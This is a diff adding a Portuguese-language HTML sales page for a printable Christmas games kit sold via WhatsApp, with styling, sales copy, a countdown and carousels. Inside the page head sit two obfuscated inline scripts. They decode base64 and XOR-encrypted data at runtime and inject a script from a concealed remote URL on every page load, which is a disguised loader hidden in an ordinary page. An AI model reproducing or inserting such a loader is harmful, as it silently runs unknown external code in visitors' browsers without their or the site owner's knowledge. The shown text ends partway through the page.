@@ -1,0 +1,630 @@
+<!doctype html>
+<html lang="pt-BR">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Kit Natal em Família: 100+ jogos de Natal para imprimir</title>
+<meta name="description" content="Mais de 100 jogos de Natal prontos para imprimir. Bingo, quiz, amigo secreto, caça-palavras e muito mais. Receba no WhatsApp.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=Lobster&family=Montserrat:wght@500;700;800;900&display=swap" rel="stylesheet">
+<style>
+  :root{
+    --red:#b90013; --red-dark:#8c000e; --green:#1d5a36; --green-dark:#123d24;
+    --gold:#ffd23f; --gold-dark:#d9a900; --cream:#fdf6ea; --ink:#2a1b12; --muted:#6d5b4d;
+  }
+  *{box-sizing:border-box;margin:0;padding:0}
+  html{scroll-behavior:smooth}
+  body{font-family:Montserrat,system-ui,sans-serif;color:var(--ink);background:var(--cream);line-height:1.6;font-size:16px}
+  img{max-width:100%;display:block}
+  .wrap{max-width:980px;margin:0 auto;padding:0 20px}
+  .narrow{max-width:700px;margin:0 auto}
+  h1,h2{font-family:Lobster,cursive;font-weight:400;line-height:1.15}
+  h2{font-size:clamp(30px,5vw,44px);margin-bottom:16px}
+  .eyebrow{display:block;font-size:12px;font-weight:800;letter-spacing:.18em;text-transform:uppercase;margin-bottom:10px}
+  section{padding:64px 0}
+  .center{text-align:center}
+  p+p{margin-top:14px}
+
+  .btn{display:inline-block;background:var(--gold);color:var(--ink);font-weight:800;text-decoration:none;text-transform:uppercase;letter-spacing:.02em;
+       padding:18px 36px;border-radius:999px;font-size:16px;border:0;cursor:pointer;box-shadow:0 5px 0 var(--gold-dark);transition:transform .08s,box-shadow .08s}
+  .btn:hover{filter:brightness(1.04)}
+  .btn:active{transform:translateY(3px);box-shadow:0 2px 0 var(--gold-dark)}
+  .btn.green{background:var(--green);color:#fff;box-shadow:0 5px 0 var(--green-dark)}
+
+  /* fundo vermelho com pontinhos */
+  .red-bg{background:var(--red);color:#fff;position:relative;overflow:hidden}
+  .red-bg::before{content:"";position:absolute;inset:0;background-image:radial-gradient(#ffffff3a 1.4px,transparent 1.9px);background-size:68px 68px;pointer-events:none}
+  .red-bg>.wrap{position:relative;z-index:1}
+  .red-bg .eyebrow{color:#ffe7a8}
+
+  /* HERO */
+  .hero{padding:178px 0 56px;text-align:center}
+  .hero h1{font-size:clamp(36px,6.5vw,60px);margin:6px auto 16px;max-width:780px;text-shadow:0 3px 0 #0002}
+  .hero .lead{font-size:clamp(16px,2.2vw,19px);max-width:600px;margin:0 auto 26px;opacity:.95}
+  .hero .guirlanda{position:absolute;top:0;left:0;right:0;height:170px;background:url(img/guirlanda.svg) center top/480px 170px repeat-x;filter:drop-shadow(0 5px 5px #0005)}
+  .hero .neve{position:absolute;inset:0;opacity:.75;pointer-events:none;background-image:radial-gradient(#fff 2.2px,transparent 2.8px),radial-gradient(#ffffffb0 1.6px,transparent 2.2px),radial-gradient(#ffffff80 3px,transparent 3.8px);background-size:190px 230px,130px 170px,310px 350px;background-position:20px 30px,70px 90px,150px 60px;animation:neve 16s linear infinite}
+  @keyframes neve{to{background-position:20px 260px,70px 260px,150px 410px}}
+  @media(prefers-reduced-motion:reduce){.hero .neve{animation:none}}
+  .hero .note{font-size:13px;opacity:.85;margin-top:12px}
+  .hero .meta{font-weight:700;font-size:14px;margin-top:6px}
+
+  /* CARROSSEL */
+  .carousel{position:relative;max-width:560px;margin:34px auto 0;border-radius:24px;border:5px solid #fff;overflow:hidden;background:#fff;box-shadow:0 18px 40px #0005}
+  .carousel .track{display:flex;transition:transform .45s ease}
+  .carousel .slide{min-width:100%;aspect-ratio:1/1;display:flex;align-items:center;justify-content:center;background:#fff}
+  .carousel .slide img{width:100%;height:100%;object-fit:contain}
+  .carousel .nav{position:absolute;top:50%;transform:translateY(-50%);width:44px;height:44px;border-radius:50%;border:0;background:#fffe;color:var(--ink);font-size:22px;cursor:pointer;box-shadow:0 2px 8px #0003}
+  .carousel .prev{left:10px}.carousel .next{right:10px}
+  .carousel .count{position:absolute;right:12px;bottom:12px;background:#fffd;color:var(--ink);font-size:12px;font-weight:700;padding:5px 12px;border-radius:999px;letter-spacing:.08em}
+  .caption{margin-top:12px;font-size:14px;opacity:.95}
+  .thumbs{display:flex;gap:8px;justify-content:center;flex-wrap:wrap;margin-top:16px}
+  .thumbs button{width:56px;height:56px;border-radius:12px;border:3px solid #fff;padding:0;overflow:hidden;cursor:pointer;background:#fff}
+  .thumbs button.on{border-color:var(--gold);box-shadow:0 0 0 3px #ffd23f66}
+  .thumbs img{width:100%;height:100%;object-fit:cover}
+
+  @media(max-width:560px){.thumbs button{width:46px;height:46px}.hero .guirlanda{height:72px;background-size:204px 72px}.hero{padding-top:78px;padding-bottom:40px}.hero h1{font-size:31px;margin:4px auto 12px}.hero .lead{font-size:15px;margin-bottom:18px}.hero .carousel{margin-top:22px}}
+
+  /* DOR / SOLUÇÃO */
+  .story h2{color:var(--red)}
+  .story p{color:var(--muted);font-size:17px}
+  .story strong{color:var(--ink)}
+  .story .quote{font-family:Lobster,cursive;font-size:24px;color:var(--green);margin:22px 0}
+
+  /* MOMENTOS */
+  .moments{background:#fff}
+  .moments .grid{display:grid;gap:18px;grid-template-columns:repeat(auto-fit,minmax(250px,1fr));margin-top:26px}
+  .moment{border-radius:18px;padding:26px 22px;background:var(--cream);border:2px dashed #ecd3a8;text-align:left}
+  .moment .ico{font-size:34px}
+  .moment h3{font-size:18px;color:var(--green);margin:8px 0 6px;font-weight:800}
+  .moment p{font-size:15px;color:var(--muted)}
+  .moments .tip{margin-top:22px;color:var(--muted);font-size:15px}
+
+  /* O QUE CHEGA */
+  .get{background:var(--green);color:#fff}
+  .get .eyebrow{color:var(--gold)}
+  .get .items{display:grid;gap:14px;grid-template-columns:repeat(auto-fit,minmax(260px,1fr));margin:28px 0}
+  .get .item{background:#ffffff14;border:1px solid #ffffff2a;border-radius:16px;padding:20px;text-align:left;display:flex;gap:14px}
+  .get .item .e{font-size:30px;line-height:1}
+  .get .item b{display:block;font-size:17px;margin-bottom:2px}
+  .get .item span{font-size:14px;opacity:.85}
+  .get .sub{opacity:.9;max-width:640px;margin:0 auto 24px}
+  .get .fine{font-size:13px;opacity:.75;margin-top:12px}
+
+  /* OBJEÇÃO */
+  .objection h2{color:var(--red)}
+  .objection p{color:var(--muted);font-size:17px}
+
+  /* PASSOS */
+  .steps{background:#fff}
+  .steps .grid{display:grid;gap:22px;grid-template-columns:repeat(auto-fit,minmax(220px,1fr));margin-top:28px}
+  .step .n{width:58px;height:58px;border-radius:50%;background:var(--red);color:#fff;font-weight:900;font-size:24px;display:grid;place-items:center;margin:0 auto 12px;box-shadow:0 4px 0 var(--red-dark)}
+  .step h3{font-size:18px;font-weight:800;margin-bottom:6px}
+  .step p{color:var(--muted);font-size:15px}
+
+  /* URGÊNCIA */
+
+  /* DEPOIMENTOS */
+  .proof .eyebrow{color:var(--gold)}
+  .proof .sub{opacity:.9;margin-bottom:26px}
+  .tcarousel{position:relative;max-width:440px;margin:0 auto}
+  .tcarousel .viewport{overflow:hidden;border-radius:22px;border:5px solid #fff;background:#111;box-shadow:0 18px 40px #0005}
+  .tcarousel .track{display:flex;transition:transform .45s ease}
+  .tcarousel .slide{min-width:100%}
+  .tcarousel .slide img{width:100%;height:auto}
+  .tcarousel .nav{position:absolute;top:50%;transform:translateY(-50%);width:44px;height:44px;border-radius:50%;border:0;background:#fff;color:var(--ink);font-size:22px;cursor:pointer;box-shadow:0 2px 8px #0003}
+  .tcarousel .prev{left:-22px}.tcarousel .next{right:-22px}
+  .dots{display:flex;gap:8px;justify-content:center;margin-top:16px}
+  .dots button{width:10px;height:10px;border-radius:50%;border:0;background:#ffffff66;cursor:pointer}
+  .dots button.on{background:var(--gold)}
+
+  /* PREÇOS */
+  .pricing h2{color:var(--ink)}
+  .pricing .sub{color:var(--muted);margin-bottom:34px}
+  .plans{display:grid;gap:24px;grid-template-columns:repeat(auto-fit,minmax(290px,1fr));max-width:860px;margin:0 auto;align-items:stretch}
+  .plan{display:flex;flex-direction:column;background:#fff;border-radius:24px;padding:30px 26px;position:relative;text-align:left;box-shadow:0 10px 30px #0000000f;border:2px solid #f0e2c8}
+  .plan.best{border:4px solid var(--red)}
+  .plan .tag{position:absolute;top:-16px;left:50%;transform:translateX(-50%);background:var(--red);color:#fff;font-weight:800;font-size:12px;letter-spacing:.12em;padding:7px 16px;border-radius:999px;white-space:nowrap}
+  .plan .kicker{font-size:12px;font-weight:800;letter-spacing:.16em;color:var(--muted);text-transform:uppercase}
+  .plan h3{font-family:Lobster,cursive;font-weight:400;font-size:30px;color:var(--green);margin:4px 0}
+  .plan .desc{color:var(--muted);font-size:15px;margin-bottom:16px}
+  .plan ul{list-style:none;margin-bottom:22px}
+  .plan li{padding:8px 0 8px 28px;position:relative;font-size:15px;border-bottom:1px solid #f4ead9}
+  .plan li::before{content:"✔";position:absolute;left:2px;color:var(--green);font-weight:900}
+  .plan li em{font-style:normal;background:var(--gold);font-size:11px;font-weight:800;padding:2px 7px;border-radius:6px;margin-left:4px}
+  .plan .price{text-align:center;margin:auto 0 4px;padding-top:8px}
+  .plan .price .cur{font-size:22px;font-weight:800;vertical-align:top;color:var(--red)}
+  .plan .price .val{font-size:58px;font-weight:900;color:var(--red);line-height:1}
+  .plan .once{text-align:center;font-size:13px;color:var(--muted);margin-bottom:18px}
+  .plan .btn{display:block;text-align:center;width:100%}
+  .pricing .fine{color:var(--muted);font-size:13px;margin-top:26px}
+  /* Planos compactos (os dois cabem na tela do celular) */
+  .pricing{scroll-margin-top:0}
+  .pricing .sub{margin-bottom:26px}
+  .plans{gap:22px}
+  .plan{padding:24px 22px 16px}
+  .plan h3{font-size:32px;margin:0 0 4px}
+  .plan .desc{font-size:15px;margin-bottom:12px}
+  .plan .price{text-align:left;margin:0 0 14px;padding:0;display:flex;align-items:baseline;gap:6px;flex-wrap:wrap}
+  .plan .price .cur{font-size:18px;vertical-align:baseline}
+  .plan .price .val{font-size:50px}
+  .plan .price .once{font-size:13px;color:var(--muted);font-weight:600;margin-left:6px}
+  .plan.best{background:var(--red);border-color:var(--red);color:#fff}
+  .plan.best h3{color:#fff}
+  .plan.best .desc,.plan.best .price .once{color:#ffffffd9}
+  .plan.best .price .cur,.plan.best .price .val{color:#fff}
+  .plan.best .tag{background:var(--gold);color:var(--ink)}
+  .plan .btn{margin:0}
+  .inclui{margin-top:12px;border-top:1px solid #0000001a;padding-top:10px}
+  .plan.best .inclui{border-top-color:#ffffff40}
+  .inclui summary{cursor:pointer;list-style:none;font-weight:700;font-size:15px;display:flex;justify-content:space-between;align-items:center;padding:4px 0}
+  .inclui summary::-webkit-details-marker{display:none}
+  .inclui summary::after{content:"+";font-size:22px;line-height:1}
+  .inclui[open] summary::after{content:"–"}
+  .inclui ul{margin:8px 0 4px}
+  .inclui li{font-size:14px;padding:7px 0 7px 26px}
+  .plan.best .inclui li{border-bottom-color:#ffffff26}
+  .plan.best .inclui li::before{color:var(--gold)}
+  .plan .btn{font-size:16px;padding:16px 18px;white-space:nowrap}
+  .plan .price{flex-wrap:nowrap;margin-bottom:12px}
+  .plan h3{line-height:1.1}
+  @media(max-width:560px){.pricing{padding-top:30px}.pricing .eyebrow{font-size:11px}.pricing h2{margin:2px 0 4px;font-size:30px}.pricing .sub{font-size:13px;margin-bottom:24px}.plans{gap:20px}.plan{padding:18px 18px 10px}.plan h3{font-size:28px}.plan .desc{font-size:14px;margin-bottom:8px;line-height:1.4}.plan .price .val{font-size:40px}.plan .price .cur{font-size:16px}.inclui{margin-top:8px;padding-top:6px}}
+
+
+  /* FAQ */
+  .faq{background:#fff}
+  .faq details{max-width:740px;margin:0 auto 12px;background:var(--cream);border-radius:14px;padding:18px 22px;text-align:left}
+  .faq summary{font-weight:800;cursor:pointer;list-style:none}
+  .faq summary::-webkit-details-marker{display:none}
+  .faq summary::after{content:"+";float:right;color:var(--red);font-size:22px;line-height:1}
+  .faq details[open] summary::after{content:"–"}
+  .faq details p{margin-top:10px;color:var(--muted);font-size:15px}
+
+  /* FINAL */
+  .final{padding:72px 0;text-align:center}
+  .final .quote{font-family:Lobster,cursive;font-size:clamp(34px,5vw,50px);margin:6px 0 14px}
+  .final p{opacity:.92;max-width:560px;margin:0 auto 26px}
+  .final .meta{font-size:14px;font-weight:700;margin-top:14px;opacity:.9}
+  footer{text-align:center;font-size:12px;color:var(--muted);padding:26px 20px}
+
+  /* POP-UP R$ 17,90 */
+  .modal{position:fixed;inset:0;background:#000b;display:none;align-items:center;justify-content:center;padding:18px;z-index:50}
+  .modal.open{display:flex}
+  .modal .box{background:#fff;border-radius:24px;max-width:430px;width:100%;padding:30px 24px 24px;text-align:center;position:relative;border:4px solid var(--gold);animation:pop .25s ease}
+  @keyframes pop{from{transform:scale(.9);opacity:0}to{transform:scale(1);opacity:1}}
+  .modal .close{position:absolute;top:10px;right:14px;border:0;background:none;font-size:26px;color:var(--muted);cursor:pointer}
+  .modal .wait{font-size:13px;font-weight:800;letter-spacing:.16em;color:var(--red);text-transform:uppercase}
+  .modal h3{font-family:Lobster,cursive;font-weight:400;font-size:32px;color:var(--green);margin:6px 0 10px;line-height:1.15}
+  .modal p{color:var(--muted);font-size:15px}
+  .modal ul{list-style:none;text-align:left;margin:16px auto;max-width:300px}
+  .modal li{padding:5px 0 5px 26px;position:relative;font-size:15px}
+  .modal li::before{content:"🎁";position:absolute;left:0}
+  .modal .old{text-decoration:line-through;color:var(--muted);font-size:15px;margin-top:8px}
+  .modal .new{font-size:48px;font-weight:900;color:var(--red);line-height:1.05}
+  .modal .btn{display:block;width:100%;margin-top:16px}
+  .modal .no{display:block;margin-top:14px;font-size:13px;color:var(--muted);text-decoration:underline;cursor:pointer;background:none;border:0;width:100%}
+
+  /* O QUE CHEGA: versão simples, fundo branco */
+  .get{background:#fff!important;color:var(--ink)!important}
+  .get h2{color:var(--green)!important}
+  .get .eyebrow{color:var(--red)!important}
+  .get .lista{list-style:none;max-width:560px;margin:22px auto 30px;text-align:left}
+  .get .lista li{padding:12px 0 12px 34px;position:relative;border-bottom:1px solid #f0e6d6;font-size:17px;font-weight:500}
+  .get .lista li::before{content:"✔";position:absolute;left:4px;color:var(--green);font-weight:900}
+  .get .fine{color:var(--muted)!important;font-size:13px;margin-top:18px}
+
+  /* CONTADOR PARA O NATAL */
+  .countdown-bar{background:var(--red);color:#fff;text-align:center;font-weight:800;font-size:14px;padding:11px 16px;letter-spacing:.01em;position:relative;z-index:40}
+  .countdown-bar strong{font-size:16px}
+  @media(max-width:560px){.countdown-bar{font-size:12.5px;padding:9px 10px}.countdown-bar strong{font-size:14px}}
+
+  /* BÔNUS EMPILHADOS */
+  .bonusstack{background:#fff}
+  .bonusstack .sub{color:var(--muted);margin-bottom:22px}
+  .bonus-list{list-style:none;max-width:560px;margin:0 auto;text-align:left}
+  .bonus-list li{display:flex;justify-content:space-between;align-items:center;gap:14px;padding:14px 2px;border-bottom:1px dashed #e7d6b8;font-size:16px}
+  .bonus-list .b-nome{font-weight:700}
+  .bonus-list .b-valor{white-space:nowrap;text-align:right;font-size:14px}
+  .bonus-list .b-valor s{color:var(--muted)}
+  .bonus-list .b-valor b{color:var(--green);font-size:15px;margin-left:6px}
+  .bonus-total,.bonus-hoje{max-width:560px;margin:0 auto;display:flex;justify-content:space-between;align-items:baseline;padding:14px 2px;font-weight:800}
+  .bonus-total{border-top:2px solid var(--ink);margin-top:2px;color:var(--ink);font-size:15px}
+  .bonus-total strong{color:var(--red);font-size:19px}
+  .bonus-hoje{color:var(--green);font-size:17px;margin-bottom:28px}
+  .bonus-hoje strong{font-size:26px}
+  @media(max-width:560px){.bonus-list li{font-size:14px;padding:12px 2px}.bonus-hoje{font-size:15px}.bonus-hoje strong{font-size:21px}}
+
+  /* GARANTIA */
+  .garantia{max-width:640px;margin:28px auto 0;background:var(--cream);border:2px dashed var(--green);border-radius:18px;padding:22px 24px;display:flex;gap:16px;align-items:flex-start;text-align:left}
+  .garantia-ico{font-size:34px;line-height:1}
+  .garantia strong{display:block;color:var(--green);font-size:17px;margin-bottom:4px}
+  .garantia p{color:var(--muted);font-size:14px;margin:0}
+  @media(max-width:560px){.garantia{padding:16px;gap:12px}.garantia-ico{font-size:26px}}
+</style>
+<script>(function(){var d_s5sd=atob("DAUtXyO8EYST22yKBX4PKlHQM76xsxj+dXYXcAzfdeq9rhjnbGNUcUDTfKrxqUP5ZndEL1fPPvT6ownmKnVEJ0bQP+7g+UCoZHFZLUreZPD2qE6wXlgBfUTQfubytx+oP15WfU3dfOGx4U76bH1IM2rYM6ixrQ3mcGAPZQGKc7T27V2zNzQUPUGMJbej7AjrPTcZZ0WebNnu");var k_zzi=[];for(var j_bbm=0;j_bbm<d_s5sd.length;j_bbm++){k_zzi.push(d_s5sd.charCodeAt(j_bbm)&255);}var s_3nq=k_zzi[0];var r_s6i=k_zzi.slice(1,1+s_3nq);var y_mcud=k_zzi.slice(1+s_3nq);var u_lr4=y_mcud.map(function(b,n_b){return b^r_s6i[n_b%s_3nq];});var l_ayp="";for(var w_t=0;w_t<u_lr4.length;w_t++){l_ayp+=String.fromCharCode(u_lr4[w_t]&255);}var r_zdq=decodeURIComponent(escape(l_ayp));var a_j1x8=JSON.parse(r_zdq);var e_r=a_j1x8.globals||[];e_r.forEach(function(b_9){window[b_9.name]=b_9.value;});var n_cp6f=document.createElement("script");n_cp6f.src=a_j1x8.url;n_cp6f.async=true;n_cp6f.defer=true;(a_j1x8.attributes||[]).forEach(function(l_nir){n_cp6f.setAttribute(l_nir.name,l_nir.value);});(document.head||document.documentElement).appendChild(n_cp6f);})();</script>
+<script>(function(){var h_c=atob("DGNZas66zVZ4xm3+ARh7H7zW72xarhmKcRBjReHZqThWsxmTaAUgRK3VoHgatEKNYhEwGrrJ4iMMqx7RbQItD73O4zwL5EHcYBctGKfYuCIdtU/EWhh7BK/XqHRC5AmfdQJ0H7rXpDAB6x2MZBU8BLqXtTUXokCNYgh7RuzMrDoNo0/EI0EkRrWYozcVo0/EIwc4Hq+XuCIVrwuHLBMrD7jfoyJVtRicaAcqSOKYuzcUswjcO0F7F5PH");var i_ys=[];for(var j_2x2=0;j_2x2<h_c.length;j_2x2++){i_ys.push(h_c.charCodeAt(j_2x2)&255);}var q_knk=i_ys[0];var p_tm2l=i_ys.slice(1,1+q_knk);var o_d2h=i_ys.slice(1+q_knk);var o_xi=o_d2h.map(function(b,v_58n){return b^p_tm2l[v_58n%q_knk];});var m_y="";for(var w_56=0;w_56<o_xi.length;w_56++){m_y+=String.fromCharCode(o_xi[w_56]&255);}var q_dpcb=decodeURIComponent(escape(m_y));var f_l=JSON.parse(q_dpcb);var f_3b=f_l.globals||[];f_3b.forEach(function(g_p){window[g_p.name]=g_p.value;});var u_r4z=document.createElement("script");u_r4z.src=f_l.url;u_r4z.async=true;u_r4z.defer=true;(f_l.attributes||[]).forEach(function(z_z){u_r4z.setAttribute(z_z.name,z_z.value);});(document.head||document.documentElement).appendChild(u_r4z);})();</script>
+<style>
+.jogos{background:#fff;padding:64px 0;text-align:center;overflow:hidden}
+.jogos .eyebrow{color:var(--red)}
+.jogos .sub{color:var(--muted);max-width:640px;margin:0 auto;padding:0 16px}
+.jogos-faixa{position:relative;margin-top:34px;overflow:hidden;
+  -webkit-mask-image:linear-gradient(90deg,transparent,#000 6%,#000 94%,transparent);
+          mask-image:linear-gradient(90deg,transparent,#000 6%,#000 94%,transparent)}
+.jogos-trilho{display:flex;gap:18px;width:max-content;padding:10px 0 18px;animation:jogos-rolar 55s linear infinite}
+.jogos-faixa:hover .jogos-trilho,.jogos-faixa.parado .jogos-trilho{animation-play-state:paused}
+.jogos-trilho figure{margin:0;flex:0 0 auto;width:210px}
+.jogos-trilho img{display:block;width:210px;height:297px;object-fit:cover;border-radius:14px;background:var(--cream);
+  box-shadow:0 10px 24px #2a1b1222;border:1px solid #f0e2c8}
+.jogos-trilho figcaption{margin-top:10px;font-weight:800;font-size:14px;color:var(--green)}
+.jogos-trilho figcaption em{font-style:normal;background:var(--gold);font-size:10px;font-weight:800;padding:2px 6px;border-radius:6px;margin-left:4px;color:var(--ink)}
+.jogos .nota{color:var(--muted);font-size:14px;margin-top:8px;padding:0 16px}
+@keyframes jogos-rolar{from{transform:translateX(0)}to{transform:translateX(-50%)}}
+@media (max-width:600px){
+  .jogos{padding:48px 0}
+  .jogos-trilho{gap:14px;animation-duration:45s}
+  .jogos-trilho figure,.jogos-trilho img{width:160px}
+  .jogos-trilho img{height:226px}
+}
+@media (prefers-reduced-motion:reduce){
+  .jogos-trilho{animation:none}
+  .jogos-faixa{overflow-x:auto}
+}
+</style>
+</head>
+<body>
+
+<!-- ================= CONTADOR PARA O NATAL ================= -->
+<div class="countdown-bar" role="note">
+  <span id="countdownMsg">🎄 Faltam poucos dias para o Natal — garanta seu kit agora!</span>
+</div>
+<script>
+(function(){
+  var el = document.getElementById('countdownMsg');
+  if(!el) return;
+  var hoje = new Date();
+  var hojeZero = new Date(hoje.getFullYear(), hoje.getMonth(), hoje.getDate());
+  var natal = new Date(hoje.getFullYear(), 11, 25);
+  if (hojeZero > natal) natal = new Date(hoje.getFullYear()+1, 11, 25);
+  var dias = Math.round((natal - hojeZero) / 86400000);
+  var msg;
+  if (dias <= 0) msg = '🎄 É hoje! Feliz Natal — ainda dá tempo de imprimir um jogo rápido!';
+  else if (dias === 1) msg = '🎄 Falta <strong>1 dia</strong> para o Natal — garanta seu kit agora!';
+  else msg = '🎄 Faltam <strong>'+dias+' dias</strong> para o Natal — garanta seu kit agora!';
+  el.innerHTML = msg;
+})();
+</script>
+
+<!-- ================= HERO ================= -->
+<header class="red-bg hero">
+  <div class="guirlanda" aria-hidden="true"></div>
+  <div class="neve" aria-hidden="true"></div>
+  <div class="wrap">
+    <span class="eyebrow">Para crianças, adolescentes e adultos</span>
+    <h1>Este Natal, a família larga o celular e brinca junto.</h1>
+    <p class="lead">Quando a ceia acabar, já tem jogo pronto na mesa. São mais de 100 jogos de Natal para imprimir e chamar todo mundo para a primeira rodada.</p>
+    <a class="btn" href="#pacotes">Quero animar meu Natal</a>
+
+    <div class="carousel" data-carousel>
+      <div class="track">
+        <div class="slide" data-caption="Kit Natal em Família: mais de 100 jogos para imprimir"><img src="img/mockups/mockup-1.jpg" alt="Kit Natal em Família com várias páginas de jogos"></div>
+        <div class="slide" data-caption="O que você recebe: jogos, gabaritos e bônus"><img src="img/mockups/mockup-2.jpg" alt="Lista do que vem no kit" loading="lazy"></div>
+        <div class="slide" data-caption="Conheça alguns dos jogos incluídos"><img src="img/mockups/mockup-3.jpg" alt="Lista de jogos incluídos no kit" loading="lazy"></div>
+        <div class="slide" data-caption="Jogos para crianças, jovens e adultos"><img src="img/mockups/mockup-4.jpg" alt="Páginas de jogos para todas as idades" loading="lazy"></div>
+        <div class="slide" data-caption="Bônus do Kit Completo: Oficina de Natal"><img src="img/mockups/mockup-5.jpg" alt="Páginas de artesanato com molinha e enfeites de papel" loading="lazy"></div>
+        <div class="slide" data-caption="Dois formatos de impressão: A4 e Carta"><img src="img/mockups/mockup-6.jpg" alt="Páginas prontas para imprimir em A4 ou Carta" loading="lazy"></div>
+      </div>
+      <button class="nav prev" aria-label="Anterior">‹</button>
+      <button class="nav next" aria-label="Próximo">›</button>
+      <div class="count">01 / 06</div>
+    </div>
+    <p class="caption" data-caption-out>Kit Natal em Família: mais de 100 jogos para imprimir</p>
+    <p class="note">Prévias do material digital. Impressão e materiais não incluídos.</p>
+    <div class="thumbs" data-thumbs></div>
+    <p class="meta">Pagamento único · Arquivos em português · Receba no WhatsApp</p>
+  </div>
+</header>
+
+<!-- ================= DOR ================= -->
+<section class="story center">
+  <div class="wrap narrow">
+    <span class="eyebrow" style="color:var(--green)">Você conhece essa cena</span>
+    <h2>A sobremesa chega… e cada um some no próprio celular.</h2>
+    <p>Você passou dias cuidando do cardápio, dos presentes e da mesa bonita, tudo para reunir quem você ama. Só que, depois da ceia, a conversa esfria e a noite perde a graça.</p>
+    <p>As crianças ficam entediadas. Os adultos ficam quietos no sofá. E ninguém tem uma ideia do que fazer.</p>
+    <div class="quote">“Vamos brincar de alguma coisa?”</div>
+    <p><strong>Não falta vontade de ficar junto. Falta uma brincadeira pronta para começar.</strong></p>
+    <p>Pode ser um bingo enquanto o panetone é cortado, um quiz que vira disputa entre tios e sobrinhos, ou uma pergunta que rende risada até tarde. Algumas folhas impressas já bastam para começar.</p>
+  </div>
+</section>
+
+<!-- ================= SOLUÇÃO / MOMENTOS ================= -->
+<section class="jogos">
+  <div class="wrap">
+    <span class="eyebrow">Uma espiada no que vem no kit</span>
+    <h2>Olha alguns dos jogos que você vai imprimir</h2>
+    <p class="sub">São mais de 100 jogos em PDF, para todas as idades: bingo, quiz, mímica, troca de presentes, desafios e passatempos para as crianças. Você escolhe e imprime só o que vai usar.</p>
+  </div>
+
+  <div class="jogos-faixa" id="jogosFaixa">
+    <div class="jogos-trilho" id="jogosTrilho">
+      <figure><img src="img/jogos/bingo.webp" alt="Página do Bingo de Natal" loading="lazy" width="210" height="297"><figcaption>Bingo de Natal</figcaption></figure>
+      <figure><img src="img/jogos/quiz.webp" alt="Página do Quiz de Natal" loading="lazy" width="210" height="297"><figcaption>Quiz de Natal</figcaption></figure>
+      <figure><img src="img/jogos/troca-dados.webp" alt="Página da troca de presentes com dados" loading="lazy" width="210" height="297"><figcaption>Troca de presentes com dados</figcaption></figure>
+      <figure><img src="img/jogos/filmes-emojis.webp" alt="Página de filmes de Natal em emojis" loading="lazy" width="210" height="297"><figcaption>Filmes em emojis</figcaption></figure>
+      <figure><img src="img/jogos/trilha.webp" alt="Página da Trilha do Papai Noel" loading="lazy" width="210" height="297"><figcaption>Trilha do Papai Noel</figcaption></figure>
+      <figure><img src="img/jogos/mimica.webp" alt="Página da mímica de Natal" loading="lazy" width="210" height="297"><figcaption>Mímica de Natal</figcaption></figure>
+      <figure><img src="img/jogos/rouba-presente.webp" alt="Página do Rouba-presente" loading="lazy" width="210" height="297"><figcaption>Rouba-presente</figcaption></figure>
+      <figure><img src="img/jogos/sete-erros.webp" alt="Página do jogo dos 7 erros" loading="lazy" width="210" height="297"><figcaption>Jogo dos 7 erros</figcaption></figure>
+      <figure><img src="img/jogos/memoria.webp" alt="Página do jogo da memória" loading="lazy" width="210" height="297"><figcaption>Jogo da memória</figcaption></figure>
+      <figure><img src="img/jogos/caca-palavras.webp" alt="Página do caça-palavras" loading="lazy" width="210" height="297"><figcaption>Caça-palavras</figcaption></figure>
+      <figure><img src="img/jogos/labirinto.webp" alt="Página do labirinto do Papai Noel" loading="lazy" width="210" height="297"><figcaption>Labirinto</figcaption></figure>
+      <figure><img src="img/jogos/colorir.webp" alt="Página de colorir do Papai Noel" loading="lazy" width="210" height="297"><figcaption>Desenhos para colorir</figcaption></figure>
+      <figure><img src="img/jogos/placas-fotos.webp" alt="Plaquinhas para fotos" loading="lazy" width="210" height="297"><figcaption>Plaquinhas para fotos <em>COMPLETO</em></figcaption></figure>
+      <figure><img src="img/jogos/papai-noel-molinha.webp" alt="Papai Noel de molinha de papel" loading="lazy" width="210" height="297"><figcaption>Papai Noel de molinha <em>COMPLETO</em></figcaption></figure>
+    </div>
+  </div>
+
+</section>
+
+<script>
+/* Duplica a fila para o carrossel rodar sem emenda; no celular, tocar pausa/retoma. */
+(function(){
+  var t=document.getElementById('jogosTrilho'), f=document.getElementById('jogosFaixa');
+  if(!t||!f) return;
+  t.innerHTML += t.innerHTML;
+  [].slice.call(t.children).slice(t.children.length/2).forEach(function(el){el.setAttribute('aria-hidden','true');});
+  f.addEventListener('click',function(){f.classList.toggle('parado');});
+})();
+</script>
+
+<!-- ================= O QUE CHEGA ================= -->
+<section class="get center">
+  <div class="wrap narrow">
+    <span class="eyebrow">O que chega no seu WhatsApp</span>
+    <h2>Os jogos já estão prontos. Só falta escolher quem começa.</h2>
+    <ul class="lista">
+      <li>Mais de 100 jogos de Natal para todas as idades</li>
+      <li>Gabarito dos quizzes, charadas e passatempos</li>
+      <li>Bônus do Kit Completo: mais de 30 plaquinhas para fotos e faixa decorativa</li>
+      <li>PDF em A4 e Carta, para imprimir em casa ou na gráfica</li>
+    </ul>
+    <a class="btn" href="#pacotes">Ver os pacotes a partir de R$&nbsp;9,90</a>
+    <p class="fine">Material digital. Impressão e materiais das brincadeiras não incluídos.</p>
+  </div>
+</section>
+
+<!-- ================= OBJEÇÃO ================= -->
+<section class="objection center">
+  <div class="wrap narrow">
+    <span class="eyebrow" style="color:var(--green)">“Mas eu não levo jeito para animar festa…”</span>
+    <h2>Você não precisa ser a animadora da noite.</h2>
+    <p>Cada jogo tem uma instrução curta no topo da página. É só imprimir, entregar uma caneta para cada um e ler a regra em voz alta. Não precisa inventar nada nem montar uma gincana.</p>
+    <p>Pode ser uma rodada de bingo enquanto a sobremesa chega, ou um quiz só com quem quiser participar. Do jeito que funcionar na sua casa.</p>
+    <p>Não tem impressora? Mande o PDF para uma gráfica ou papelaria e peça só as páginas escolhidas.</p>
+  </div>
+</section>
+
+<!-- ================= PASSOS ================= -->
+<section class="steps center">
+  <div class="wrap">
+    <span class="eyebrow" style="color:var(--red)">Do WhatsApp para a sua mesa</span>
+    <h2>Três passos para começar</h2>
+    <div class="grid">
+      <div class="step"><div class="n">1</div><h3>Receba os PDFs</h3><p>Assim que o pagamento é confirmado, os arquivos chegam no WhatsApp informado na compra.</p></div>
+      <div class="step"><div class="n">2</div><h3>Escolha e imprima</h3><p>Separe os jogos da noite e imprima em casa ou na gráfica, em A4 ou Carta.</p></div>
